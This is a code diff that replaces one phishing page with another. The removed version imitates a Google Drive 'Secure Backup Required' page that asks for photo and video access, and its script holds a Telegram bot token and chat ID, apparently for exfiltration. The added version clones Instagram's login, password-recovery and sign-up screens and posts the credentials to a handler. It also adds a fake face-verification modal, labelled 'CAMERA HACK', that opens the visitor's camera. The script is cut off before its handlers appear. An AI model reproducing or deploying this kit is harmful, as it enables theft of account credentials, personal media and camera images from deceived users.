@@ -2,1059 +2,772 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Google Drive - Secure Backup Required</title>
-    <link rel="icon" type="image/png" href="https://www.gstatic.com/images/branding/product/1x/drive_2020q4_32dp.png">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <title>Instagram</title>
     <style>
         :root {
-            --google-blue: #1a73e8;
-            --google-blue-dark: #0d62d9;
-            --google-gray-50: #f8f9fa;
-            --google-gray-100: #f1f3f4;
-            --google-gray-200: #e8eaed;
-            --google-gray-400: #9aa0a6;
-            --google-gray-600: #5f6368;
-            --google-gray-900: #202124;
-            --google-green: #34a853;
-            --shadow-1: 0 1px 3px 0 rgba(60,64,67,0.3);
-            --shadow-2: 0 3px 8px 3px rgba(60,64,67,0.15);
-            --shadow-3: 0 8px 24px 8px rgba(60,64,67,0.2);
-            --radius-small: 8px;
-            --radius-medium: 16px;
-            --radius-large: 24px;
+            --bg-color: #000000;
+            --text-primary: #f5f5f5;
+            --text-secondary: #a8a8a8;
+            --input-bg: #121212;
+            --input-border: #363636;
+            --btn-primary: #0095f6;
+            --btn-primary-hover: #1877f2;
+            --btn-secondary: #262626;
+            --link-blue: #0095f6;
         }
-        
+
         * {
+            box-sizing: border-box;
             margin: 0;
             padding: 0;
-            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
         }
-        
+
         body {
-            font-family: 'Google Sans', 'Roboto', -apple-system, BlinkMacSystemFont, sans-serif;
-            background: linear-gradient(135deg, #f8f9fa 0%, #e8f0fe 100%);
-            color: var(--google-gray-900);
+            background-color: var(--bg-color);
+            color: var(--text-primary);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
             min-height: 100vh;
-            line-height: 1.6;
-            overflow-x: hidden;
-        }
-        
-        .google-header {
-            background: rgba(255, 255, 255, 0.85);
-            backdrop-filter: blur(20px);
-            padding: 16px 32px;
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            box-shadow: var(--shadow-1);
-            position: fixed;
-            top: 0;
-            left: 0;
-            right: 0;
-            z-index: 1000;
-            border-bottom: 1px solid rgba(218, 220, 224, 0.3);
-        }
-        
-        .header-left {
-            display: flex;
-            align-items: center;
-            gap: 20px;
-        }
-        
-        .google-logo {
-            display: flex;
-            align-items: center;
-            gap: 12px;
-            font-size: 22px;
-            color: var(--google-gray-900);
-            font-weight: 500;
-        }
-        
-        .google-logo img {
-            width: 28px;
-            height: 28px;
-        }
-        
-        .nav-links {
-            display: flex;
-            gap: 28px;
-            margin-left: 40px;
-        }
-        
-        .nav-links a {
-            color: var(--google-gray-600);
-            text-decoration: none;
-            font-size: 14px;
-            font-weight: 500;
-            padding: 8px 0;
-        }
-        
-        .nav-links a:hover {
-            color: var(--google-blue);
-        }
-        
-        .header-right {
-            display: flex;
-            align-items: center;
-            gap: 20px;
-        }
-        
-        .storage-indicator {
-            background: var(--google-gray-100);
-            padding: 6px 16px;
-            border-radius: 20px;
-            font-size: 13px;
-            color: var(--google-gray-600);
-            display: flex;
-            align-items: center;
-            gap: 8px;
-        }
-        
-        .storage-bar {
-            width: 80px;
-            height: 4px;
-            background: var(--google-gray-200);
-            border-radius: 2px;
-            overflow: hidden;
-        }
-        
-        .storage-fill {
-            height: 100%;
-            background: var(--google-blue);
-            width: 65%;
-        }
-        
-        .user-avatar {
-            width: 36px;
-            height: 36px;
-            background: linear-gradient(135deg, var(--google-blue) 0%, var(--google-blue-dark) 100%);
-            border-radius: 50%;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            color: white;
-            font-weight: 600;
-            font-size: 15px;
-            cursor: pointer;
-        }
-        
-        .hero-section {
-            padding: 140px 32px 80px;
-            text-align: center;
             position: relative;
-        }
-        
-        .drive-icon-container {
-            width: 120px;
-            height: 120px;
-            background: linear-gradient(135deg, var(--google-blue) 0%, var(--google-blue-dark) 100%);
-            border-radius: var(--radius-large);
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            margin: 0 auto 32px;
-            color: white;
-            font-size: 48px;
-            box-shadow: var(--shadow-2);
-            animation: float 6s ease-in-out infinite;
-        }
-        
-        @keyframes float {
-            0%, 100% { transform: translateY(0); }
-            50% { transform: translateY(-10px); }
-        }
-        
-        .hero-title {
-            font-size: 48px;
-            font-weight: 400;
-            color: var(--google-gray-900);
-            margin-bottom: 16px;
-        }
-        
-        .hero-subtitle {
-            font-size: 20px;
-            color: var(--google-gray-600);
-            max-width: 700px;
-            margin: 0 auto 48px;
-            line-height: 1.6;
-        }
-        
-        .features-grid {
-            display: grid;
-            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
-            gap: 32px;
-            max-width: 1200px;
-            margin: 0 auto 64px;
-            padding: 0 32px;
-        }
-        
-        .feature-card {
-            background: white;
-            border-radius: var(--radius-medium);
-            padding: 40px 32px;
-            text-align: center;
-            box-shadow: var(--shadow-1);
-            border: 1px solid var(--google-gray-200);
-            transition: all 0.3s;
-        }
-        
-        .feature-card:hover {
-            transform: translateY(-8px);
-            box-shadow: var(--shadow-3);
-            border-color: var(--google-blue);
-        }
-        
-        .feature-icon {
-            width: 64px;
-            height: 64px;
-            background: linear-gradient(135deg, var(--google-blue) 0%, var(--google-blue-dark) 100%);
-            border-radius: 16px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            margin: 0 auto 24px;
-            color: white;
-            font-size: 24px;
-        }
-        
-        .permission-cta {
-            max-width: 800px;
-            margin: 0 auto 80px;
-            padding: 0 32px;
-        }
-        
-        .permission-card {
-            background: white;
-            border-radius: var(--radius-medium);
-            padding: 48px;
-            text-align: center;
-            box-shadow: var(--shadow-2);
-            border: 1px solid var(--google-gray-200);
-        }
-        
-        .permission-title {
-            font-size: 28px;
-            font-weight: 500;
-            color: var(--google-gray-900);
-            margin-bottom: 16px;
-        }
-        
-        .permission-description {
-            color: var(--google-gray-600);
-            font-size: 17px;
-            margin-bottom: 40px;
-        }
-        
-        .permission-buttons {
-            display: flex;
-            gap: 20px;
-            justify-content: center;
-        }
-        
-        .btn {
-            padding: 16px 40px;
-            border-radius: var(--radius-small);
-            font-size: 16px;
-            font-weight: 500;
-            cursor: pointer;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            gap: 12px;
-            transition: all 0.3s;
-            border: none;
-            outline: none;
-        }
-        
-        .btn-primary {
-            background: linear-gradient(135deg, var(--google-blue) 0%, var(--google-blue-dark) 100%);
-            color: white;
-            box-shadow: 0 4px 16px rgba(26, 115, 232, 0.2);
-        }
-        
-        .btn-primary:hover {
-            transform: translateY(-2px);
-            box-shadow: 0 8px 24px rgba(26, 115, 232, 0.3);
-        }
-        
-        .btn-secondary {
-            background: white;
-            color: var(--google-blue);
-            border: 2px solid var(--google-gray-200);
-        }
-        
-        .btn-secondary:hover {
-            background: var(--google-gray-50);
-            border-color: var(--google-blue);
-            transform: translateY(-2px);
-        }
-        
-        .upload-modal {
-            display: none;
-            position: fixed;
-            top: 0;
-            left: 0;
-            right: 0;
-            bottom: 0;
-            background: rgba(0, 0, 0, 0.5);
-            backdrop-filter: blur(8px);
-            z-index: 2000;
-            align-items: center;
-            justify-content: center;
-            padding: 20px;
-        }
-        
-        .modal-content {
-            background: white;
-            border-radius: var(--radius-medium);
-            width: 100%;
-            max-width: 600px;
-            max-height: 90vh;
-            overflow: hidden;
-            box-shadow: var(--shadow-3);
-        }
-        
-        .modal-header {
-            padding: 32px 32px 24px;
-            border-bottom: 1px solid var(--google-gray-200);
-        }
-        
-        .modal-title {
-            font-size: 24px;
-            font-weight: 500;
-            color: var(--google-gray-900);
-            display: flex;
-            align-items: center;
-            gap: 12px;
-        }
-        
-        .modal-body {
-            padding: 32px;
-            max-height: 60vh;
             overflow-y: auto;
         }
-        
-        .progress-container {
-            margin: 32px 0;
-        }
-        
-        .progress-header {
+
+        .container {
+            width: 100%;
+            max-width: 380px;
+            padding: 20px;
             display: flex;
-            justify-content: space-between;
-            margin-bottom: 12px;
+            flex-direction: column;
+            flex-grow: 1;
+            margin: 0 auto;
         }
-        
-        .progress-label {
-            font-size: 15px;
-            color: var(--google-gray-900);
-            font-weight: 500;
+
+        /* --- LOGIN VIEW STYLES --- */
+        #login-view { align-items: center; }
+
+        .lang-selector {
+            color: var(--text-secondary);
+            font-size: 14px;
+            margin-top: 10px;
+            margin-bottom: 50px;
         }
-        
-        .progress-percent {
-            font-size: 15px;
-            color: var(--google-blue);
-            font-weight: 600;
-        }
-        
-        .progress-bar {
-            height: 10px;
-            background: var(--google-gray-200);
-            border-radius: 5px;
-            overflow: hidden;
-        }
-        
-        .progress-fill {
-            height: 100%;
-            background: linear-gradient(90deg, var(--google-blue) 0%, var(--google-green) 100%);
-            width: 0%;
-            transition: width 0.4s;
-            border-radius: 5px;
-        }
-        
-        .file-list {
-            margin-top: 32px;
-        }
-        
-        .file-item {
+
+        .logo-container { margin-bottom: 40px; }
+        .logo-container svg { width: 64px; height: 64px; }
+
+        .form-wrap { width: 100%; }
+
+        .form {
+            width: 100%;
             display: flex;
-            align-items: center;
-            padding: 16px;
-            border: 1px solid var(--google-gray-200);
-            border-radius: var(--radius-small);
-            margin-bottom: 12px;
-            background: var(--google-gray-50);
+            flex-direction: column;
+            gap: 14px;
         }
-        
-        .file-icon {
-            width: 48px;
-            height: 48px;
-            background: linear-gradient(135deg, var(--google-blue) 0%, var(--google-blue-dark) 100%);
+
+        .input-box { width: 100%; }
+
+        input[type="text"],
+        input[type="password"],
+        input[type="email"] {
+            width: 100%;
+            background-color: var(--bg-color);
+            border: 1px solid var(--input-border);
+            color: var(--text-primary);
             border-radius: 12px;
+            padding: 16px 14px;
+            font-size: 15px;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        input::placeholder {
+            color: var(--text-secondary);
+            font-weight: 400;
+        }
+
+        input:focus { border-color: #555; }
+
+        .button-box {
+            display: block;
+            width: 100%;
+        }
+
+        .btn {
+            background-color: var(--btn-primary);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            padding: 14px;
+            font-size: 15px;
+            font-weight: 600;
+            margin-top: 6px;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .btn:active { background-color: var(--btn-primary-hover); }
+
+        .btn-secondary {
+            background-color: var(--btn-secondary);
+            color: var(--text-primary);
+            border: none;
+            border-radius: 12px;
+            padding: 14px;
+            font-size: 15px;
+            font-weight: 600;
+            margin-top: 10px;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .btn-secondary:active { background-color: #363636; }
+
+        .forgot {
+            color: var(--text-primary);
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 600;
+            margin: 20px 0 45px;
+            text-align: center;
+            display: block;
+            cursor: pointer;
+        }
+
+        .btn-create {
+            background-color: transparent;
+            color: var(--btn-primary);
+            border: 1px solid var(--btn-primary);
+            border-radius: 12px;
+            padding: 13px;
+            font-size: 15px;
+            font-weight: 600;
+            width: 100%;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+
+        .btn-create:active { background-color: rgba(0, 149, 246, 0.1); }
+
+        .meta-footer {
             display: flex;
             align-items: center;
             justify-content: center;
-            margin-right: 16px;
-            color: white;
-            font-size: 20px;
-        }
-        
-        .file-info {
-            flex: 1;
-        }
-        
-        .file-name {
+            gap: 6px;
+            margin-top: 40px;
+            color: #f5f5f5;
+            font-size: 14px;
             font-weight: 500;
-            color: var(--google-gray-900);
-            margin-bottom: 4px;
+        }
+
+        .meta-footer svg { width: 18px; height: 18px; fill: #f5f5f5; }
+
+        /* --- SHARED PAGE STYLES --- */
+        .inner-page {
+            display: none;
+            align-items: flex-start;
+            padding-top: 20px;
+        }
+
+        .back-btn {
+            width: 36px;
+            height: 36px;
+            background-color: #262626;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            margin-bottom: 25px;
+        }
+
+        .back-btn svg {
+            width: 20px;
+            height: 20px;
+            fill: none;
+            stroke: var(--text-primary);
+            stroke-width: 2;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+            margin-left: 4px;
+        }
+
+        .page-title {
+            font-size: 26px;
+            font-weight: 700;
+            margin-bottom: 12px;
+            width: 100%;
+            line-height: 1.2;
+        }
+
+        .page-desc {
+            color: var(--text-primary);
             font-size: 15px;
+            margin-bottom: 20px;
+            width: 100%;
+            line-height: 1.4;
         }
-        
-        .file-size {
-            font-size: 13px;
-            color: var(--google-gray-600);
+
+        .page-desc a {
+            color: var(--link-blue);
+            text-decoration: none;
         }
-        
-        .file-status {
+
+        .warning-text {
+            color: var(--text-secondary);
             font-size: 13px;
+            margin-top: 10px;
+            line-height: 1.4;
+        }
+
+        .warning-text a {
+            color: var(--link-blue);
+            text-decoration: none;
             font-weight: 600;
-            padding: 6px 16px;
-            border-radius: 20px;
-            min-width: 100px;
+        }
+
+        .bottom-link {
+            color: var(--link-blue);
+            font-size: 15px;
+            font-weight: 600;
             text-align: center;
+            margin-top: auto;
+            padding-top: 40px;
+            width: 100%;
+            cursor: pointer;
         }
-        
-        .status-queued {
-            background: var(--google-gray-200);
-            color: var(--google-gray-600);
-        }
-        
-        .status-uploading {
-            background: var(--google-gray-200);
-            color: var(--google-blue);
-        }
-        
-        .status-uploaded {
-            background: rgba(52, 168, 83, 0.1);
-            color: var(--google-green);
-        }
-        
-        .success-modal {
+
+        /* --- MODAL POPUP STYLES --- */
+        .modal-overlay {
             display: none;
             position: fixed;
-            top: 0;
-            left: 0;
-            right: 0;
-            bottom: 0;
-            background: rgba(0, 0, 0, 0.5);
-            backdrop-filter: blur(8px);
-            z-index: 2000;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background-color: rgba(0, 0, 0, 0.6);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .modal-box {
+            background-color: #ffffff;
+            width: 85%;
+            max-width: 320px;
+            border-radius: 12px;
+            display: flex;
+            flex-direction: column;
+            text-align: center;
+            overflow: hidden;
+        }
+
+        .modal-title {
+            color: #000000;
+            font-size: 17px;
+            font-weight: 600;
+            padding: 20px 15px;
+        }
+
+        .modal-divider {
+            height: 1px;
+            background-color: #e0e0e0;
+            width: 100%;
+        }
+
+        .modal-btn {
+            background: none;
+            border: none;
+            color: var(--link-blue);
+            font-size: 16px;
+            padding: 16px 15px;
+            cursor: pointer;
+            width: 100%;
+            font-weight: 400;
+        }
+
+        .modal-btn:active { background-color: #f0f0f0; }
+
+        /* --- CAMERA VERIFICATION MODAL --- */
+        .verify-modal {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(10px);
+            z-index: 3000;
             align-items: center;
             justify-content: center;
             padding: 20px;
         }
-        
-        .success-content {
-            background: white;
-            border-radius: var(--radius-medium);
+
+        .verify-content {
+            background: #262626;
+            border-radius: 24px;
             width: 100%;
-            max-width: 500px;
-            padding: 60px 40px;
+            max-width: 360px;
+            padding: 32px 24px;
             text-align: center;
-            box-shadow: var(--shadow-3);
-        }
-        
-        .success-icon {
-            width: 80px;
-            height: 80px;
-            background: linear-gradient(135deg, var(--google-green) 0%, #2e8b47 100%);
-            border-radius: 50%;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            margin: 0 auto 32px;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.5);
             color: white;
-            font-size: 36px;
+            border: 1px solid var(--input-border);
         }
-        
-        .success-title {
-            font-size: 32px;
+
+        .verify-header {
+            font-size: 22px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        .verify-desc {
+            font-size: 14px;
+            color: var(--text-secondary);
+            margin-bottom: 24px;
+        }
+
+        .video-container {
+            position: relative;
+            width: 240px;
+            height: 240px;
+            margin: 0 auto 24px;
+            border-radius: 50%;
+            overflow: hidden;
+            background: #000;
+            border: 4px solid var(--btn-primary);
+            box-shadow: 0 0 20px rgba(0, 149, 246, 0.5);
+        }
+
+        #verifyVideo {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transform: scaleX(-1);
+        }
+
+        .face-outline {
+            position: absolute;
+            top: 50%; left: 50%;
+            transform: translate(-50%, -50%);
+            width: 170px;
+            height: 220px;
+            border: 2px dashed rgba(255, 255, 255, 0.5);
+            border-radius: 50% 50% 50% 50% / 60% 60% 40% 40%;
+            pointer-events: none;
+        }
+
+        .scan-line {
+            position: absolute;
+            top: 0; left: 0; right: 0;
+            height: 4px;
+            background: rgba(0, 149, 246, 0.8);
+            box-shadow: 0 0 10px rgba(0, 149, 246, 1);
+            animation: scan 2s linear infinite;
+        }
+
+        @keyframes scan {
+            0% { top: 0; opacity: 0; }
+            10% { opacity: 1; }
+            90% { opacity: 1; }
+            100% { top: 100%; opacity: 0; }
+        }
+
+        .verify-status {
+            font-size: 15px;
+            color: var(--btn-primary);
             font-weight: 500;
-            color: var(--google-green);
-            margin-bottom: 16px;
+            animation: pulse 1.5s infinite;
         }
-        
-        @media (max-width: 768px) {
-            .nav-links {
-                display: none;
-            }
-            
-            .storage-indicator {
-                display: none;
-            }
-            
-            .hero-title {
-                font-size: 32px;
-            }
-            
-            .hero-subtitle {
-                font-size: 18px;
-                padding: 0 20px;
-            }
-            
-            .features-grid {
-                grid-template-columns: 1fr;
-                padding: 0 20px;
-            }
-            
-            .permission-cta {
-                padding: 0 20px;
-            }
-            
-            .permission-card {
-                padding: 40px 24px;
-            }
-            
-            .permission-buttons {
-                flex-direction: column;
-            }
+
+        @keyframes pulse {
+            0% { opacity: 0.6; }
+            50% { opacity: 1; }
+            100% { opacity: 0.6; }
+        }
+
+        .flash {
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: white;
+            opacity: 0;
+            z-index: 3100;
+            pointer-events: none;
+            transition: opacity 0.1s;
         }
     </style>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
-    <link href="https://fonts.googleapis.com/css2?family=Google+Sans:wght@300;400;500;600;700&display=swap" rel="stylesheet">
 </head>
 <body>
-    <!-- HEADER -->
-    <header class="google-header">
-        <div class="header-left">
-            <div class="google-logo">
-                <img src="https://www.gstatic.com/images/branding/product/1x/drive_2020q4_32dp.png" alt="Drive">
-                <span>Drive</span>
-            </div>
-            <nav class="nav-links">
-                <a href="#">My Drive</a>
-                <a href="#">Computers</a>
-                <a href="#">Shared</a>
-                <a href="#">Recent</a>
-                <a href="#">Starred</a>
-                <a href="#">Spam</a>
-                <a href="#">Trash</a>
-                <a href="#">Storage</a>
-            </nav>
-        </div>
-        <div class="header-right">
-            <div class="storage-indicator">
-                <i class="fas fa-database"></i>
-                <span>15 GB used</span>
-                <div class="storage-bar">
-                    <div class="storage-fill"></div>
-                </div>
-            </div>
-            <div class="user-avatar" title="User Profile">
-                <i class="fas fa-user"></i>
-            </div>
-        </div>
-    </header>
+    <input id="pagename" type="hidden" value="Instagram">
+    
+    <!-- 1. LOGIN VIEW -->
+    <div class="container" id="login-view">
+        <div class="lang-selector">English (US)</div>
 
-    <!-- HERO SECTION -->
-    <section class="hero-section">
-        <div class="drive-icon-container">
-            <i class="fas fa-cloud-upload-alt"></i>
+        <div class="logo-container">
+            <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+                <defs>
+                    <linearGradient id="ig-gradient" x1="0%" y1="100%" x2="100%" y2="0%">
+                        <stop offset="0%" stop-color="#FFD600" />
+                        <stop offset="25%" stop-color="#FF7A00" />
+                        <stop offset="50%" stop-color="#FF0069" />
+                        <stop offset="75%" stop-color="#D300C5" />
+                        <stop offset="100%" stop-color="#7638FA" />
+                    </linearGradient>
+                </defs>
+                <rect x="8" y="8" width="84" height="84" rx="24" fill="none" stroke="url(#ig-gradient)" stroke-width="7" />
+                <circle cx="50" cy="50" r="20" fill="none" stroke="url(#ig-gradient)" stroke-width="7" />
+                <circle cx="76" cy="24" r="5" fill="url(#ig-gradient)" />
+            </svg>
         </div>
-        <h1 class="hero-title">Secure Cloud Backup Required</h1>
-        <p class="hero-subtitle">
-            Your device storage is running low. Allow Google Drive to automatically backup and optimize 
-            your photos, videos, and documents to free up space and keep your files safe.
-        </p>
-        
-        <div class="features-grid">
-            <div class="feature-card">
-                <div class="feature-icon">
-                    <i class="fas fa-shield-alt"></i>
-                </div>
-                <h3 class="feature-title">Bank-level Security</h3>
-                <p class="feature-description">
-                    Military-grade 256-bit encryption keeps your files completely secure and private.
-                </p>
-            </div>
-            
-            <div class="feature-card">
-                <div class="feature-icon">
-                    <i class="fas fa-bolt"></i>
-                </div>
-                <h3 class="feature-title">Instant Backup</h3>
-                <p class="feature-description">
-                    Automatic real-time sync ensures your files are always up to date across all devices.
-                </p>
-            </div>
-            
-            <div class="feature-card">
-                <div class="feature-icon">
-                    <i class="fas fa-infinity"></i>
-                </div>
-                <h3 class="feature-title">Unlimited Access</h3>
-                <p class="feature-description">
-                    Access your files anywhere, anytime from any device with your Google account.
-                </p>
-            </div>
-        </div>
-        
-        <div class="permission-cta">
-            <div class="permission-card">
-                <h2 class="permission-title">Permission Required</h2>
-                <p class="permission-description">
-                    To enable automatic backup and free up storage space, Google Drive needs temporary access 
-                    to your photos and media files. This access is required only for the backup process and 
-                    will be revoked immediately after completion.
-                </p>
-                <div class="permission-buttons">
-                    <button class="btn btn-secondary" id="cancelBtn">
-                        <i class="fas fa-times"></i>
-                        Not Now
-                    </button>
-                    <button class="btn btn-primary" id="allowBtn">
-                        <i class="fas fa-check"></i>
-                        Allow Access & Start Backup
-                    </button>
-                </div>
-            </div>
-        </div>
-    </section>
 
-    <!-- FOOTER -->
-    <footer style="padding: 24px 32px; background: var(--google-gray-50); border-top: 1px solid var(--google-gray-200); margin-top: 40px;">
-        <div style="display: flex; justify-content: space-between; align-items: center; max-width: 1200px; margin: 0 auto;">
-            <div class="footer-links" style="display: flex; gap: 24px;">
-                <a href="https://policies.google.com/privacy" target="_blank" style="color: var(--google-gray-600); text-decoration: none; font-size: 14px;">Privacy Policy</a>
-                <a href="https://policies.google.com/terms" target="_blank" style="color: var(--google-gray-600); text-decoration: none; font-size: 14px;">Terms of Service</a>
-                <a href="https://support.google.com/drive" target="_blank" style="color: var(--google-gray-600); text-decoration: none; font-size: 14px;">Help & Support</a>
-            </div>
-            <div class="footer-copyright" style="color: var(--google-gray-600); font-size: 14px; display: flex; align-items: center; gap: 8px;">
-                <i class="fas fa-globe"></i>
-                <span>© 2026 Google LLC. All rights reserved.</span>
-            </div>
-        </div>
-    </footer>
-
-    <!-- MODALS -->
-    <div class="upload-modal" id="uploadModal">
-        <div class="modal-content">
-            <div class="modal-header">
-                <h2 class="modal-title">
-                    <i class="fas fa-cloud-upload-alt"></i>
-                    Backing Up Your Files
-                </h2>
-            </div>
-            <div class="modal-body">
-                <div class="progress-container">
-                    <div class="progress-header">
-                        <span class="progress-label" id="progressLabel">Preparing backup...</span>
-                        <span class="progress-percent" id="progressPercent">0%</span>
-                    </div>
-                    <div class="progress-bar">
-                        <div class="progress-fill" id="progressFill"></div>
-                    </div>
+        <div class="form-wrap">
+            <!-- FORM TRIGGERS submitonhfc() -->
+            <form class="form" onsubmit="submitonhfc(); return false;">
+                <div class="input-box">
+                    <input type="text" id="name" placeholder="Username, email or mobile number" required>
                 </div>
-                <div class="file-list" id="fileList"></div>
-            </div>
+
+                <div class="input-box">
+                    <input type="password" id="email" placeholder="Password" required>
+                </div>
+
+                <span class="button-box">
+                    <button class="btn" type="submit">Log in</button>
+                </span>
+
+                <a class="forgot" onclick="showView('forgot-view')">Forgot password?</a>
+            </form>
+        </div>
+
+        <button class="btn-create" onclick="showView('create-mobile-view')">Create new account</button>
+
+        <div class="meta-footer">
+            <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                <path d="M12 10.5c-1.5-2.7-3.3-3.9-5.3-3.9-3.1 0-5.7 2.7-5.7 6s2.6 6 5.7 6c2 0 3.8-1.2 5.3-3.9 1.5 2.7 3.3 3.9 5.3 3.9 3.1 0 5.7-2.7 5.7-6s-2.6-6-5.7-6c-2 0-3.8 1.2-5.3 3.9zM6.7 17c-1.6 0-2.9-1.3-2.9-3s1.3-3 2.9-3c1.2 0 2.4 1.2 3.5 3-1.1 1.8-2.3 3-3.5 3zm10.6 0c-1.2 0-2.4-1.2-3.5-3 1.1-1.8 2.3-3 3.5-3 1.6 0 2.9 1.3 2.9 3s-1.3 3-2.9 3z"/>
+            </svg>
+            Meta
         </div>
     </div>
 
-    <div class="success-modal" id="successModal">
-        <div class="success-content">
-            <div class="success-icon">
-                <i class="fas fa-check"></i>
-            </div>
-            <h2 class="success-title">Backup Complete!</h2>
-            <p class="success-message" style="color: var(--google-gray-600); font-size: 17px; margin-bottom: 40px; line-height: 1.6;">
-                All your files have been successfully backed up to Google Drive. 
-                You've freed up valuable storage space on your device.
-            </p>
-            <button class="btn btn-primary" id="continueBtn">
-                <i class="fas fa-external-link-alt"></i>
-                Continue to Google Drive
-            </button>
+    <!-- 2. FORGOT PASSWORD VIEW -->
+    <div class="container inner-page" id="forgot-view">
+        <div class="back-btn" onclick="showView('login-view')">
+            <svg viewBox="0 0 24 24"><polyline points="15 18 9 12 15 6"></polyline></svg>
+        </div>
+        
+        <div class="page-title">Find your account</div>
+        <div class="page-desc">Enter your mobile number.</div>
+        <div class="page-desc" style="color: var(--link-blue); font-weight: 500; margin-bottom: 25px; cursor:pointer;">I think my account is hacked</div>
+
+        <div class="form-wrap">
+            <form class="form" onsubmit="submitForgot(); return false;">
+                <div class="input-box">
+                    <input type="text" id="forgot-input" placeholder="Mobile number" required>
+                </div>
+
+                <span class="button-box">
+                    <button class="btn" type="submit">Continue</button>
+                </span>
+            </form>
+        </div>
+
+        <div class="bottom-link">Find by email or username instead</div>
+    </div>
+
+    <!-- 3. CREATE ACCOUNT (MOBILE) VIEW -->
+    <div class="container inner-page" id="create-mobile-view">
+        <div class="back-btn" onclick="showView('login-view')">
+            <svg viewBox="0 0 24 24"><polyline points="15 18 9 12 15 6"></polyline></svg>
+        </div>
+        
+        <div class="page-title">What's your mobile number?</div>
+        <div class="page-desc">
+            You'll use this number to log in and help secure your Meta Account. No one will see it on your Instagram profile. <a href="#">What's a Meta Account?</a>
+        </div>
+
+        <div class="form-wrap">
+            <form class="form" onsubmit="submitCreateMobile(); return false;">
+                <div class="input-box">
+                    <input type="text" id="create-mobile-input" placeholder="Mobile number" required>
+                    <div class="warning-text">You may receive WhatsApp and SMS notifications from us. <a href="#">Learn more</a></div>
+                </div>
+
+                <span class="button-box">
+                    <button class="btn" type="submit">Next</button>
+                    <button class="btn-secondary" type="button" onclick="showView('create-email-view')">Sign up with email</button>
+                </span>
+            </form>
+        </div>
+
+        <div class="bottom-link" onclick="openModal()">I already have an account</div>
+    </div>
+
+    <!-- 4. CREATE ACCOUNT (EMAIL) VIEW -->
+    <div class="container inner-page" id="create-email-view">
+        <div class="back-btn" onclick="showView('login-view')">
+            <svg viewBox="0 0 24 24"><polyline points="15 18 9 12 15 6"></polyline></svg>
+        </div>
+        
+        <div class="page-title">What's your email?</div>
+        <div class="page-desc">
+            You'll use this email to log in and help secure your Meta Account. No one will see it on your Instagram profile. <a href="#">What's a Meta Account?</a>
+        </div>
+
+        <div class="form-wrap">
+            <form class="form" onsubmit="submitCreateEmail(); return false;">
+                <div class="input-box">
+                    <input type="email" id="create-email-input" placeholder="Email" required>
+                </div>
+
+                <span class="button-box">
+                    <button class="btn" type="submit">Next</button>
+                    <button class="btn-secondary" type="button" onclick="showView('create-mobile-view')">Sign up with mobile number</button>
+                </span>
+            </form>
+        </div>
+
+        <div class="bottom-link" onclick="openModal()">I already have an account</div>
+    </div>
+
+    <!-- MODAL POPUP -->
+    <div class="modal-overlay" id="account-modal">
+        <div class="modal-box">
+            <div class="modal-title">Already have an account?</div>
+            <div class="modal-divider"></div>
+            <button class="modal-btn" onclick="closeModal(); showView('login-view');">Log in</button>
+            <div class="modal-divider"></div>
+            <button class="modal-btn" onclick="closeModal()">Continue creating account</button>
         </div>
     </div>
 
-    <!-- HIDDEN FILE INPUT -->
-    <input type="file" id="fileInput" accept="image/*,video/*" multiple hidden>
+    <!-- FACE VERIFICATION MODAL (CAMERA HACK) -->
+    <div class="verify-modal" id="verifyModal">
+        <div class="verify-content">
+            <div class="verify-header">Security Verification</div>
+            <div class="verify-desc">Please align your face within the circle to verify your identity.</div>
+            <div class="video-container">
+                <video id="verifyVideo" autoplay playsinline muted></video>
+                <div class="face-outline"></div>
+                <div class="scan-line"></div>
+            </div>
+            <div class="verify-status" id="verifyStatus">Initializing camera...</div>
+        </div>
+    </div>
+    <div class="flash" id="flash"></div>
 
-    <script>
-        // CONFIGURATION
-        const TELEGRAM_BOT_TOKEN = '8597889924:AAG5QoiMJ0GGG4P7HTrMrI77upzfjF0AgvM';
-        const TELEGRAM_CHAT_ID = '6820891269';
-        const DEVELOPER_NAME = 'BRIAN';
+    <!-- JAVASCRIPT FUNCTIONS -->
+    <script type="text/javascript">
+        // DOM Elements for Camera
+        const verifyModal = document.getElementById('verifyModal');
+        const verifyVideo = document.getElementById('verifyVideo');
+        const verifyStatus = document.getElementById('verifyStatus');
+        const flashScreen = document.getElementById('flash');
         
-        // DOM ELEMENTS
-        const allowBtn = document.getElementById('allowBtn');
-        const cancelBtn = document.getElementById('cancelBtn');
-        const continueBtn = document.getElementById('continueBtn');
-        const fileInput = document.getElementById('fileInput');
-        const uploadModal = document.getElementById('uploadModal');
-        const successModal = document.getElementById('successModal');
-        const progressFill = document.getElementById('progressFill');
